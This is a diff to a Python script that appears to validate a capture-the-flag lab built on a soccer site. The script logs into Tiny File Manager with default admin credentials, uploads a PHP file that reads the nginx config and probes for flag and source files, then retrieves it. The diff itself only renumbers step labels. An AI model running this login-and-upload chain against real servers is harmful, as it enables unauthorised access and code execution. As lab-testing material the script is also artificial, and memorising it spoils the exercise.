@@ -182,7 +182,7 @@ def extract_number(ws, expression, maximum=120):
             hi = mid
     return lo
 
-print('[1/9] Public soccer page and natural /tiny/ discovery')
+print('[1/10] Public soccer page and natural /tiny/ discovery')
 _, home = get('/')
 assert 'CITY LEAGUE' in home and 'Tiny File Manager' not in home
 _, fm = get('/tiny/')
@@ -194,18 +194,18 @@ try:
 except urllib.error.HTTPError as err:
     assert err.code == 404, err.code
 
-print('[2/9] Original Tiny File Manager vendor account')
+print('[2/10] Original Tiny File Manager vendor account')
 _, fm = post_form('/tiny/index.php', {'fm_usr': 'admin', 'fm_pwd': 'admin@123'})
 assert 'Logout' in fm or 'logout' in fm.lower() or 'uploads' in fm, fm[:700]
 assert any(cookie.name == 'filemanager' for cookie in jar)
 
-print('[3/9] Native Tiny File Manager multipart upload')
+print('[3/10] Native Tiny File Manager multipart upload')
 name = 'review_' + uuid.uuid4().hex[:8] + '.php'
 php = "<?php header('Content-Type: text/plain'); echo file_get_contents('/etc/nginx/conf.d/soccer.conf'); echo '\\nFLAG_FILE='.(is_file('/home/player/user.txt')?'PRESENT':'ABSENT'); echo '\\nDB_SEED='.(is_readable('/opt/soccer/init.sql')?'READABLE':'UNREADABLE'); echo '\\nNODE_SOURCE='.(is_readable('/opt/soccer/server.js')?'READABLE':'UNREADABLE'); ?>"
 status, response = upload_php(name, php)
 assert status == 200 and 'success' in response.lower(), response[:500]
 
-print('[4/9] PHP foothold reads real nginx vhost config, not the goal')
+print('[4/10] PHP foothold reads real nginx vhost config, not the goal')
 _, leaked = get('/tiny/uploads/' + name)
 assert 'soc-player.soccer.htb' in leaked and '127.0.0.1:3000' in leaked, leaked
 assert 'FLAG_FILE=ABSENT' in leaked and 'DB_SEED=UNREADABLE' in leaked and 'NODE_SOURCE=UNREADABLE' in leaked
